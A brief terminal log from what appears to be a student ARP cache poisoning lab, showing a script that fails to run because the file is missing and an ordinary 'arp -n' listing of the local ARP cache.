+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ python3 /volumes/task1b_reply.py
+python3: can't open file '/volumes/task1b_reply.py': [Errno 2] No such file or directory
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # 3. On Host A: Verify if cache was updated
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ arp -n
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:06   C                     br-d82a14c4711c
+10.0.2.2                 ether   52:54:00:12:35:00   C                     enp0s3
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$
